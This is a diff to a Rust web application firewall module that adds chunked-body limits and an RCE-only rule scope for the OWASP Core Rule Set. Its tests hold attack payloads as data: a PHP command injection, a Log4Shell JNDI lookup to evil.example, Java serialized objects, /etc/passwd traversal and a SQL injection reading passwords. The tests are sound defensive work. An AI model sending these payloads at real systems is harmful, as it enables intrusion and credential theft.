@@ -17,13 +17,20 @@
 //! request is [`Verdict::Failed`] for that request. Neither reaches the xDS
 //! thread or a worker thread, so routes without a profile never notice.
 //!
-//! What is inspected: the request line, the headers and, when the request
-//! says its length and it is at most [`BODY_LIMIT`], the body. A longer
-//! body, or one of unknown length, goes to the backend uninspected (its
-//! headers and arguments are still inspected), as AWS WAF, Cloud Armor and
-//! the other cloud WAFs do past their limits. The body is read before the
-//! request is forwarded, so the backend gets nothing of a request the rules
-//! deny. Responses are not inspected.
+//! What is inspected: the request line, the headers and a body of at most
+//! [`BODY_LIMIT`], whether it says its length or not (chunked). The body is
+//! read before the request is forwarded, so the backend gets nothing of a
+//! request the rules deny. Responses are not inspected.
+//!
+//! A body that says it is longer is answered 413, or, when the profile
+//! passes large bodies, goes to the backend uninspected (its headers and
+//! arguments are still inspected), as AWS WAF and the other cloud WAFs can
+//! do past their limits. A body of unknown length that turns out longer is
+//! answered 413 either way: Pingora keeps only [`BODY_LIMIT`] of a body it
+//! has read, so it could not forward the rest. DetectionOnly reads no body
+//! of unknown length, as it must forward whatever it gets, and passes large
+//! bodies. A gRPC body is read only when it says its length and fits: a
+//! stream need not end before the backend answers.
 
 use std::collections::{BTreeMap, HashMap};
 use std::fmt::Write as _;
@@ -32,7 +39,7 @@ use std::path::{Path, PathBuf};
 use std::sync::{Arc, OnceLock};
 use std::time::{Duration, Instant};
 
-use gw_model::v1alpha1::{HttpRouteTable, WafExclusion, WafProfile, WafTechnology};
+use gw_model::v1alpha1::{HttpRouteTable, WafExclusion, WafProfile, WafScope, WafTechnology};
 use log::{debug, error, info, log_enabled, warn};
 use pingora::prelude::*;
 use zentinel_modsec::{ModSecurity, Transaction};
@@ -55,11 +62,42 @@ const TECHNOLOGY_TAGS: &[(WafTechnology, &[&str])] = &[
     (WafTechnology::Windows, &["platform-windows", "language-powershell"]),
 ];
 
+/// Scope RCE leaves out the rules with these tags: those against protocol
+/// abuse, file inclusion, SQL injection, XSS, session fixation and
+/// scanners. Left are the rules against command, PHP, Java and generic code
+/// injection (932, 933, 934, 944) and the anomaly scoring.
+const RCE_OUT_TAGS: &[&str] = &[
+    "attack-protocol",
+    "attack-multipart-header",
+    "attack-deprecated-header",
+    "attack-lfi",
+    "attack-rfi",
+    "attack-xss",
+    "attack-sqli",
+    "attack-fixation",
+    "attack-reputation-scanner",
+    "attack-generic",
+];
+
+/// Rules with those tags that scope RCE keeps, as they stop RCE exploits:
+/// 920420, a content type not allowed (PHPUnit's `eval-stdin.php`, Java
+/// serialized objects), and 930100/930110, path traversal (NemesIIS, CVE-
+/// 2026-142748). None of them denied a clean request in the measurements of
+/// docs/design/waf.md once text/plain is allowed.
+const RCE_KEEP: &[u32] = &[920420, 930100, 930110];
+
+/// Scope RCE allows these content types: CRS's, and text/plain, which
+/// browsers' beacons (`navigator.sendBeacon`) send.
+const RCE_CONTENT_TYPES: &str = "|application/x-www-form-urlencoded| |multipart/form-data| |text/xml| |application/xml| |application/soap+xml| |application/json| |text/plain|";
+
 /// One compiled profile.
 pub struct Waf {
     engine: ModSecurity,
     /// Matches are logged, and the request goes on.
     pub detection_only: bool,
+    /// A body that says it is longer than [`BODY_LIMIT`] is forwarded
+    /// uninspected instead of answered 413.
+    pass_large_bodies: bool,
 }
 
 /// What the rules decided.
@@ -70,6 +108,8 @@ pub enum Verdict {
     Failed,
     /// Answer with this status, or close the connection when `drop` is set.
     Deny { status: u16, drop: bool, rules: Vec<String> },
+    /// The body is longer than the rules can see: answer 413.
+    TooLarge,
 }
 
 /// What the rules made of a request.
@@ -80,7 +120,8 @@ pub struct Inspection {
     /// one that compared it with the threshold (949110).
     pub matched: Vec<String>,
     /// Why the request's body went to the backend uninspected, if it did:
-    /// "too_large" (over [`BODY_LIMIT`]) or "unknown_length".
+    /// "too_large" (over [`BODY_LIMIT`]) or "unknown_length" (DetectionOnly,
+    /// or a gRPC stream).
     pub body_skipped: Option<&'static str>,
     /// Time spent running the rules, not waiting for the body.
     pub engine_time: Duration,
@@ -135,6 +176,11 @@ struct Crs {
     dir: PathBuf,
     /// The technologies of each rule that has some.
     technologies: BTreeMap<u32, Vec<WafTechnology>>,
+    /// The rules scope RCE leaves out.
+    rce_out: Vec<u32>,
+    /// Whether `unicode.mapping` is there, ModSecurity's code page map:
+    /// `urlDecodeUni` needs it to map `%uff0e` to `.`, as ModSecurity does.
+    unicode_map: bool,
 }
 
 /// The Core Rule Set, read once.
@@ -154,6 +200,7 @@ impl Crs {
     fn read(dir: &Path) -> Result<Crs, String> {
         let rules = dir.join("rules");
         let mut technologies = BTreeMap::new();
+        let mut rce_out = Vec::new();
         let entries = std::fs::read_dir(&rules).map_err(|e| format!("{}: {e}", rules.display()))?;
         for entry in entries {
             let path = entry.map_err(|e| format!("{}: {e}", rules.display()))?.path();
@@ -161,18 +208,51 @@ impl Crs {
             if name.starts_with("REQUEST-") && name.ends_with(".conf") {
                 let text = std::fs::read_to_string(&path).map_err(|e| format!("{}: {e}", path.display()))?;
                 technologies.extend(rule_technologies(&text));
+                rce_out.extend(rce_removed(&text));
             }
         }
         if technologies.is_empty() {
             return Err(format!("{}: no Core Rule Set rules", rules.display()));
         }
-        Ok(Crs { dir: dir.to_path_buf(), technologies })
+        let unicode_map = dir.join("unicode.mapping").is_file();
+        if !unicode_map {
+            warn!("waf: no unicode.mapping in {}: %u escapes of full-width characters are not mapped", dir.display());
+        }
+        rce_out.sort_unstable();
+        Ok(Crs { dir: dir.to_path_buf(), technologies, rce_out, unicode_map })
     }
 }
 
 /// The technologies of each rule of a rules file that has some tag of
 /// [`TECHNOLOGY_TAGS`].
 fn rule_technologies(text: &str) -> Vec<(u32, Vec<WafTechnology>)> {
+    rule_tags(text)
+        .into_iter()
+        .filter_map(|(id, tags)| {
+            let mut techs = Vec::new();
+            for tag in tags {
+                for (tech, names) in TECHNOLOGY_TAGS {
+                    if names.contains(&tag.as_str()) && !techs.contains(tech) {
+                        techs.push(*tech);
+                    }
+                }
+            }
+            (!techs.is_empty()).then_some((id, techs))
+        })
+        .collect()
+}
+
+/// The rules of a rules file that scope RCE leaves out.
+fn rce_removed(text: &str) -> Vec<u32> {
+    rule_tags(text)
+        .into_iter()
+        .filter(|(id, tags)| !RCE_KEEP.contains(id) && tags.iter().any(|t| RCE_OUT_TAGS.contains(&t.as_str())))
+        .map(|(id, _)| id)
+        .collect()
+}
+
+/// The tags of each rule of a rules file.
+fn rule_tags(text: &str) -> Vec<(u32, Vec<String>)> {
     let mut out = Vec::new();
     // A directive goes on while its lines end with a backslash.
     let mut directive = String::new();
@@ -191,20 +271,13 @@ fn rule_technologies(text: &str) -> Vec<(u32, Vec<WafTechnology>)> {
         let Some(id) = action(&d, "id:").and_then(|v| v.parse().ok()) else {
             continue; // the rest of a chain: its first rule has the tags
         };
-        let mut techs = Vec::new();
+        let mut tags = Vec::new();
         let mut rest = d.as_str();
         while let Some(i) = rest.find("tag:'") {
             rest = &rest[i + 5..];
-            let tag = &rest[..rest.find('\'').unwrap_or(rest.len())];
-            for (tech, tags) in TECHNOLOGY_TAGS {
-                if tags.contains(&tag) && !techs.contains(tech) {
-                    techs.push(*tech);
-                }
-            }
+            tags.push(rest[..rest.find('\'').unwrap_or(rest.len())].to_string());
         }
-        if !techs.is_empty() {
-            out.push((id, techs));
-        }
+        out.push((id, tags));
     }
     out
 }
@@ -221,12 +294,16 @@ impl Waf {
         let rules = directives(p, crs)?;
         let engine = ModSecurity::from_string(&rules).map_err(|e| e.to_string())?;
         info!("waf profile {}: {} rules, paranoia level {}", p.name, engine.rule_count(), p.paranoia_level);
-        Ok(Arc::new(Waf { engine, detection_only: p.detection_only }))
+        Ok(Arc::new(Waf {
+            engine,
+            detection_only: p.detection_only,
+            pass_large_bodies: p.pass_large_bodies || p.detection_only,
+        }))
     }
 
     #[cfg(test)]
     fn from_rules(rules: &str) -> Self {
-        Waf { engine: ModSecurity::from_string(rules).expect("rules"), detection_only: false }
+        Waf { engine: ModSecurity::from_string(rules).expect("rules"), detection_only: false, pass_large_bodies: false }
     }
 
     /// Runs the rules on the request, reading its body when [`BODY_LIMIT`]
@@ -253,37 +330,58 @@ impl Waf {
             log_matches(&tx);
             return Ok(Inspection { verdict, matched: matched(&tx), body_skipped: None, engine_time });
         }
-        let length = session
-            .req_header()
+        let req = session.req_header();
+        let length = req
             .headers
             .get(http::header::CONTENT_LENGTH)
             .and_then(|v| v.to_str().ok())
             .and_then(|v| v.parse::<usize>().ok());
+        let grpc = req
+            .headers
+            .get(http::header::CONTENT_TYPE)
+            .and_then(|v| v.to_str().ok())
+            .is_some_and(|v| v.get(..16).is_some_and(|p| p.eq_ignore_ascii_case("application/grpc")));
         let mut body_skipped = None;
         if !session.as_mut().is_body_empty() {
-            match length {
-                Some(l) if l <= BODY_LIMIT => {
-                    session.as_mut().enable_retry_buffering();
-                    // After a panic the rest of the body is still read, so
-                    // that all of it is in the buffer to forward.
-                    let mut panicked = false;
-                    while let Some(chunk) = session.read_request_body().await? {
-                        if panicked {
-                            continue;
-                        }
-                        let start = Instant::now();
-                        match guarded(|| tx.append_request_body(&chunk)) {
-                            Some(r) => r.or_err(ErrorType::InternalError, "waf body")?,
-                            None => panicked = true,
-                        }
-                        engine_time += start.elapsed();
+            let read = match length {
+                Some(l) if l <= BODY_LIMIT => true,
+                Some(_) if self.pass_large_bodies || grpc => {
+                    body_skipped = Some("too_large");
+                    false
+                }
+                Some(_) => return Ok(too_large(engine_time)),
+                None if self.detection_only || grpc => {
+                    body_skipped = Some("unknown_length");
+                    false
+                }
+                None => true,
+            };
+            if read {
+                session.as_mut().enable_retry_buffering();
+                // After a panic the rest of the body is still read, so
+                // that all of it is in the buffer to forward.
+                let mut panicked = false;
+                let mut total = 0;
+                while let Some(chunk) = session.read_request_body().await? {
+                    // Only a body of unknown length can get here: Pingora
+                    // stops a longer one at its Content-Length.
+                    total += chunk.len();
+                    if total > BODY_LIMIT {
+                        return Ok(too_large(engine_time));
                     }
                     if panicked {
-                        return failed(session, engine_time);
+                        continue;
                     }
+                    let start = Instant::now();
+                    match guarded(|| tx.append_request_body(&chunk)) {
+                        Some(r) => r.or_err(ErrorType::InternalError, "waf body")?,
+                        None => panicked = true,
+                    }
+                    engine_time += start.elapsed();
                 }
-                Some(_) => body_skipped = Some("too_large"),
-                None => body_skipped = Some("unknown_length"),
+                if panicked {
+                    return failed(session, engine_time);
+                }
             }
         }
         let start = Instant::now();
@@ -322,6 +420,10 @@ impl Waf {
         let _ = tx.process_request_headers();
         tx
     }
+}
+
+fn too_large(engine_time: Duration) -> Inspection {
+    Inspection { verdict: Verdict::TooLarge, matched: Vec::new(), body_skipped: None, engine_time }
 }
 
 /// Phase 2: the body, if it was appended, and the arguments.
@@ -377,12 +479,33 @@ fn directives(p: &WafProfile, crs: &Crs) -> Result<String, String> {
     let paranoia = p.paranoia_level.clamp(1, 4);
     let mut d = String::new();
     // Writing to a String cannot fail.
-    let _ = writeln!(d, "SecRuleEngine On\nSecRequestBodyAccess On\nInclude {dir}/crs-setup.conf");
+    let _ = writeln!(d, "SecRuleEngine On\nSecRequestBodyAccess On");
+    if crs.unicode_map {
+        // Code page 20127 (US-ASCII), as ModSecurity's modsecurity.conf.
+        let _ = writeln!(d, "SecUnicodeMapFile {dir}/unicode.mapping 20127");
+    }
+    let _ = writeln!(d, "Include {dir}/crs-setup.conf");
     let _ = writeln!(
         d,
         "SecAction \"id:900000,phase:1,pass,t:none,nolog,tag:'OWASP_CRS',setvar:tx.blocking_paranoia_level={paranoia}\""
     );
+    let rce = p.scope() == WafScope::Rce;
+    if rce {
+        let _ = writeln!(
+            d,
+            "SecAction \"id:900220,phase:1,pass,t:none,nolog,tag:'OWASP_CRS',setvar:'tx.allowed_request_content_type={RCE_CONTENT_TYPES}'\""
+        );
+    }
     let _ = writeln!(d, "Include {dir}/rules/REQUEST-*.conf");
+    if rce {
+        for ids in crs.rce_out.chunks(64) {
+            let ids: Vec<String> = ids.iter().map(u32::to_string).collect();
+            let _ = writeln!(d, "SecRuleRemoveById {}", ids.join(" "));
+        }
+        // Akamai Bot Manager's cookie looks like a Unix command to 932270:
+        // 85% of the clean requests it denied in the measurements.
+        let _ = writeln!(d, "SecRuleUpdateTargetById 932270 \"!REQUEST_COOKIES:_abck\"");
+    }
     // A rule runs when one of its technologies is listed: some are for
     // both Unix and Windows.
     let without: Vec<WafTechnology> = p.without().collect();
@@ -514,7 +637,12 @@ SecRule ARGS "@rx e" "id:941100,phase:2,tag:'attack-xss'"
     }
 
     fn crs_of(text: &str) -> Crs {
-        Crs { dir: "/crs".into(), technologies: rule_technologies(text).into_iter().collect() }
+        Crs {
+            dir: "/crs".into(),
+            technologies: rule_technologies(text).into_iter().collect(),
+            rce_out: rce_removed(text),
+            unicode_map: false,
+        }
     }
 
     #[test]
@@ -782,5 +910,52 @@ SecRule ARGS:a "@streq 4" "id:4,phase:1,pass,log"
         let mut p = profile(&[], vec![]);
         p.paranoia_level = 2;
         assert!(matches!(run(&Waf::compile(&p, crs).unwrap(), &shoes, b""), Verdict::Deny { .. }));
+    }
+
+    #[test]
+    fn rce_scope_directives() {
+        let crs = crs_of(concat!(
+            "SecRule ARGS \"@rx a\" \"id:920100,phase:2,block,tag:'attack-protocol'\"\n",
+            "SecRule ARGS \"@rx a\" \"id:920420,phase:2,block,tag:'attack-protocol'\"\n",
+            "SecRule ARGS \"@rx a\" \"id:930100,phase:2,block,tag:'attack-lfi'\"\n",
+            "SecRule ARGS \"@rx a\" \"id:932100,phase:2,block,tag:'attack-rce'\"\n",
+            "SecRule ARGS \"@rx a\" \"id:942100,phase:2,block,tag:'attack-sqli'\"\n",
+        ));
+        let mut p = profile(&[], vec![]);
+        let all = directives(&p, &crs).unwrap();
+        assert!(!all.contains("920100") && !all.contains("text/plain") && !all.contains("_abck"), "{all}");
+        p.scope = WafScope::Rce as i32;
+        let rce = directives(&p, &crs).unwrap();
+        assert!(rce.contains("SecRuleRemoveById 920100 942100\n"), "{rce}");
+        assert!(rce.contains("|text/plain|") && rce.contains("!REQUEST_COOKIES:_abck"), "{rce}");
+    }
+
+    /// Scope RCE: RCE payloads denied, a SQL injection and a beacon not.
+    #[test]
+    fn crs_rce_scope() {
+        let Ok(crs) = crs() else { return };
+        let mut p = profile(&[], vec![]);
+        p.paranoia_level = 1;
+        p.scope = WafScope::Rce as i32;
+        let waf = Waf::compile(&p, crs).unwrap();
+        let headers = |ct| [("Host", "a.example"), ("User-Agent", "t"), ("Accept", "*/*"), ("Content-Type", ct)];
+        let form = request("POST", "/", &headers("application/x-www-form-urlencoded"));
+        assert!(matches!(run(&waf, &form, b"x=<?php system('id'); ?>"), Verdict::Deny { .. }));
+        let log4shell = crs_request("/?q=%24%7Bjndi%3Aldap%3A%2F%2Fevil.example%2Fa%7D");
+        assert!(matches!(run(&waf, &log4shell, b""), Verdict::Deny { .. }));
+        let java = request("POST", "/", &headers("application/x-java-serialized-object"));
+        assert!(matches!(run(&waf, &java, b"\xac\xed\x00\x05sr"), Verdict::Deny { .. }));
+        let traversal = crs_request("/static/..%2f..%2f..%2fetc/passwd");
+        assert!(matches!(run(&waf, &traversal, b""), Verdict::Deny { .. }));
+        let sqli = crs_request("/?q=1%20UNION%20SELECT%20password%20FROM%20users--");
+        assert_eq!(run(&waf, &sqli, b""), Verdict::Pass);
+        let beacon = request("POST", "/collect", &headers("text/plain;charset=UTF-8"));
+        assert_eq!(run(&waf, &beacon, br#"{"e":"page_view","t":1765000000}"#), Verdict::Pass);
+        let cookie = request(
+            "GET",
+            "/",
+            &[("Host", "a.example"), ("User-Agent", "t"), ("Accept", "*/*"), ("Cookie", "_abck=0~-1~YAAQ; x=1")],
+        );
+        assert_eq!(run(&waf, &cookie, b""), Verdict::Pass);
     }
 }
